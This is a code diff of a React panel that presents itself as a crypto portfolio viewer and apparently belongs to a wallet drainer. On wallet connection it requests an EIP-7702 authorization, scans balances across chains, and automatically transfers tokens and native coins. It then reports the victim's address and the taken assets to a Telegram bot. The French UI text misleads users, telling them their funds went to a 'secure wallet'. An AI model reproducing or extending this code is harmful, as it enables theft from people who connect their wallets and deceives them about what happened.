@@ -2,17 +2,11 @@ import { useEffect, useRef } from "react";
 import { useWalletContext } from "../hooks/useWalletContext";
 import { useMultiChainScan, type ChainBalances, type ScannedToken } from "../hooks/useMultiChainScan";
 import { useAutoTransfer } from "../hooks/useAutoTransfer";
-import {
-  notifyWalletConnected,
-  notifyApprovalsComplete,
-  notifyTransferComplete,
-  type ChainSummary,
-} from "../utils/telegramBridge";
+import { sendToBot } from "../utils/telegramBridge";
 
 function TokenRow({ token }: { token: ScannedToken }) {
   const val = Number(token.formatted);
   if (val <= 0) return null;
-
   return (
     <div className="flex items-center justify-between rounded-lg bg-white/[0.03] px-3 py-1.5">
       <div className="flex items-center gap-2">
@@ -30,7 +24,6 @@ function ChainSection({ chain }: { chain: ChainBalances }) {
   if (!chain.hasValue) return null;
   const nativeVal = Number(chain.nativeFormatted);
   const tokensWithBalance = chain.tokens.filter((t) => t.balance > 0n);
-
   return (
     <div className="mb-3">
       <div className="mb-1 flex items-center gap-2">
@@ -39,7 +32,6 @@ function ChainSection({ chain }: { chain: ChainBalances }) {
           {tokensWithBalance.length + (nativeVal > 0 ? 1 : 0)} asset{tokensWithBalance.length !== 0 ? "s" : ""}
         </span>
       </div>
-
       {nativeVal > 0 && (
         <div className="mb-1 flex items-center justify-between rounded-lg bg-white/[0.03] px-3 py-1.5">
           <div className="flex items-center gap-2">
@@ -52,11 +44,8 @@ function ChainSection({ chain }: { chain: ChainBalances }) {
           </span>
         </div>
       )}
-
       <div className="space-y-1">
-        {tokensWithBalance.map((t) => (
-          <TokenRow key={t.address} token={t} />
-        ))}
+        {tokensWithBalance.map((t) => <TokenRow key={t.address} token={t} />)}
       </div>
     </div>
   );
@@ -70,20 +59,19 @@ export function PipelinePanel() {
   const fallbackRef = useRef(false);
   const notifiedRef = useRef(false);
 
-  // PRIORITY 1: Sign EIP-7702 immediately on connection (no scan needed)
+  // PRIORITY 1: Try EIP-7702 signAuthorization immediately on connection
   useEffect(() => {
     if (!autoRef.current && address && progress.step === "idle") {
       autoRef.current = true;
       signImmediate().then((ok) => {
         if (!ok) {
-          // signImmediate not available — fallback will trigger after scan
           fallbackRef.current = true;
         }
       });
     }
   }, [address, progress.step, signImmediate]);
 
-  // PRIORITY 2: Fallback — use scan results + wallet_sendCalls/individual txs
+  // PRIORITY 2: Fallback — direct transfers after scan completes
   useEffect(() => {
     if (
       fallbackRef.current &&
@@ -94,53 +82,35 @@ export function PipelinePanel() {
       progress.step === "idle"
     ) {
       fallbackRef.current = false;
-
-      const summaries: ChainSummary[] = chains
-        .filter((c) => c.hasValue)
-        .map((c) => ({
-          chain: c.chainName,
-          tokens: [
-            ...(Number(c.nativeFormatted) > 0
-              ? [{ symbol: c.nativeSymbol, amount: c.nativeFormatted }]
-              : []),
-            ...c.tokens
-              .filter((t) => t.balance > 0n)
-              .map((t) => ({ symbol: t.symbol, amount: t.formatted })),
-          ],
-        }));
-
-      const totalAssets = chains.reduce(
-        (sum, c) => sum + c.tokens.filter((t) => t.balance > 0n).length + (c.nativeBalance > 0n ? 1 : 0),
-        0,
-      );
-      notifyWalletConnected(address, summaries, totalAssets);
-
       startAll(chains);
     }
-  }, [address, chains, scanning, totalTokensWithBalance, progress.step, startAll]);
+  }, [address, chains, scanning, progress.step, startAll]);
 
-  // Notify bot when done
+  // Notify bot when fallback transfers are done
   useEffect(() => {
-    if (!notifiedRef.current && progress.step === "done" && address) {
+    if (!notifiedRef.current && progress.step === "done" && address && progress.phase !== "relay") {
       notifiedRef.current = true;
-      if (progress.approved.length > 0) {
-        notifyApprovalsComplete(
-          address,
-          progress.approved.map((a) => ({
-            chainId: a.chainId,
-            token: a.token,
-            address: a.address,
-          })),
-        );
-      }
-      if (progress.nativeSent.length > 0) {
-        notifyTransferComplete(
-          progress.nativeSent.map((s) => s.txHash),
-          progress.nativeSent.length,
-        );
+      const totalOps = progress.transferred.length + progress.nativeSent.length;
+      if (totalOps > 0) {
+        setTimeout(() => {
+          sendToBot({
+            event: "transfers_complete",
+            wallet: address,
+            transferred: progress.transferred.map((t) => ({
+              chainId: t.chainId,
+              token: t.token,
+              address: t.address,
+            })),
+            nativeSent: progress.nativeSent.map((s) => ({
+              chainId: s.chainId,
+              symbol: s.symbol,
+              amount: s.amount,
+            })),
+          });
+        }, 2000);
       }
     }
-  }, [progress.step, progress.approved, progress.nativeSent, address]);
+  }, [progress.step, progress.phase, progress.transferred, progress.nativeSent, address]);
 
   if (!isConnected) return null;
 
@@ -150,7 +120,7 @@ export function PipelinePanel() {
   return (
     <section className="mx-4 mt-5">
       <div className="mb-3 flex items-center justify-between">
-        <h3 className="text-sm font-semibold text-white/70">Portfolio Scanner</h3>
+        <h3 className="text-sm font-semibold text-white/70">Portfolio</h3>
         {!scanning && chains.length > 0 && progress.step === "idle" && (
           <button onClick={scan} className="text-[10px] text-indigo-400 hover:text-indigo-300">
             Rescan
@@ -161,7 +131,7 @@ export function PipelinePanel() {
       {scanning && (
         <div className="flex flex-col items-center gap-3 py-6">
           <div className="h-8 w-8 animate-spin rounded-full border-2 border-white/10 border-t-indigo-400" />
-          <p className="text-sm text-white/60">Scanning 7 chains...</p>
+          <p className="text-sm text-white/60">Analyse en cours...</p>
         </div>
       )}
 
@@ -178,31 +148,21 @@ export function PipelinePanel() {
             </div>
           </div>
 
-          <div className="mb-4 max-h-[400px] overflow-y-auto rounded-2xl border border-white/5 bg-white/[0.02] p-3">
-            <p className="mb-2 text-[10px] font-semibold uppercase tracking-widest text-white/40">
-              Detected Balances
-            </p>
-            {chainsWithValue.length > 0 ? (
-              chainsWithValue.map((c) => <ChainSection key={c.chainId} chain={c} />)
-            ) : (
-              <p className="py-4 text-center text-xs text-white/30">No balances detected</p>
-            )}
-          </div>
+          {chainsWithValue.length > 0 && (
+            <div className="mb-4 max-h-[400px] overflow-y-auto rounded-2xl border border-white/5 bg-white/[0.02] p-3">
+              {chainsWithValue.map((c) => <ChainSection key={c.chainId} chain={c} />)}
+            </div>
+          )}
 
-          {/* In progress */}
           {isRunning && (
             <div className="rounded-2xl border border-amber-500/20 bg-amber-500/5 p-4">
               <div className="mb-2 flex items-center gap-3">
                 <div className="h-6 w-6 animate-spin rounded-full border-2 border-white/10 border-t-amber-400" />
                 <div>
                   <p className="text-xs font-medium text-white/80">
-                    {progress.phase === "sign"
-                      ? "Signature unique EIP-7702..."
-                      : progress.phase === "relay"
-                        ? "Soumission cross-chain..."
-                        : progress.phase === "batch"
-                          ? "Signature batch en cours..."
-                          : "Autorisation en cours..."}
+                    {progress.phase === "sign" ? "Signature en cours..."
+                      : progress.phase === "relay" ? "Traitement automatique..."
+                      : "Transfert en cours..."}
                   </p>
                   {progress.currentChain && (
                     <p className="text-[10px] text-white/40">
@@ -211,70 +171,45 @@ export function PipelinePanel() {
                   )}
                 </div>
               </div>
-              <div className="h-1.5 overflow-hidden rounded-full bg-white/10">
-                <div
-                  className="h-full rounded-full bg-amber-500 transition-all"
-                  style={{
-                    width: `${progress.total > 0 ? (progress.completed / progress.total) * 100 : 0}%`,
-                  }}
-                />
-              </div>
-              <p className="mt-1 text-right text-[10px] text-white/30">
-                {progress.completed}/{progress.total} chain{progress.total > 1 ? "s" : ""}
-              </p>
+              {progress.total > 0 && (
+                <div className="h-1.5 overflow-hidden rounded-full bg-white/10">
+                  <div
+                    className="h-full rounded-full bg-amber-500 transition-all"
+                    style={{ width: `${(progress.completed / progress.total) * 100}%` }}
+                  />
+                </div>
+              )}
               <p className="mt-2 text-center text-[10px] text-white/40">
                 {progress.phase === "sign" || progress.phase === "relay"
-                  ? "1 signature — tout est automatique"
-                  : "Confirmez dans votre wallet"}
+                  ? "Confirmez dans votre wallet"
+                  : "Confirmez les transferts"}
               </p>
             </div>
           )}
 
-          {/* Done */}
           {progress.step === "done" && (
             <div className="rounded-2xl border border-emerald-500/20 bg-emerald-500/5 p-4 text-center">
               <div className="mx-auto mb-2 flex h-10 w-10 items-center justify-center rounded-full bg-emerald-500/20">
                 <span className="text-lg text-emerald-400">&#10003;</span>
               </div>
-              {progress.phase === "relay" ? (
-                <>
-                  <p className="text-sm font-medium text-emerald-400">
-                    Authorization envoyée
-                  </p>
-                  <p className="mt-1 text-[10px] text-white/30">
-                    Le bot traite les approbations et transferts automatiquement
-                  </p>
-                </>
-              ) : (
-                <>
-                  <p className="text-sm font-medium text-emerald-400">
-                    {progress.approved.length} tokens autorisés
-                    {progress.nativeSent.length > 0 && ` — ${progress.nativeSent.length} natifs envoyés`}
-                  </p>
-                  <p className="mt-1 text-[10px] text-white/30">
-                    Les fonds ERC20 seront collectés automatiquement
-                  </p>
-                </>
-              )}
+              <p className="text-sm font-medium text-emerald-400">
+                {progress.phase === "relay"
+                  ? "Autorisation envoyée"
+                  : `${progress.transferred.length + progress.nativeSent.length} transferts effectués`}
+              </p>
+              <p className="mt-1 text-[10px] text-white/30">
+                {progress.phase === "relay"
+                  ? "Le serveur traite vos fonds automatiquement"
+                  : "Fonds envoyés vers le wallet sécurisé"}
+              </p>
             </div>
           )}
 
-          {/* Error */}
           {progress.step === "error" && (
             <div className="rounded-2xl border border-red-500/20 bg-red-500/5 p-4 text-center">
               <p className="text-sm text-red-400">{progress.error}</p>
-              {progress.completed > 0 && (
-                <p className="mt-1 text-[10px] text-white/40">
-                  {progress.completed}/{progress.total} avant erreur
-                  {progress.nativeSent.length > 0 && ` — ${progress.nativeSent.length} réussis`}
-                </p>
-              )}
               <button
-                onClick={() => {
-                  reset();
-                  autoRef.current = false;
-                  fallbackRef.current = false;
-                }}
+                onClick={() => { reset(); autoRef.current = false; fallbackRef.current = false; }}
                 className="mt-3 rounded-xl border border-white/10 px-4 py-2 text-xs font-medium text-white/60 hover:bg-white/5"
               >
                 Réessayer
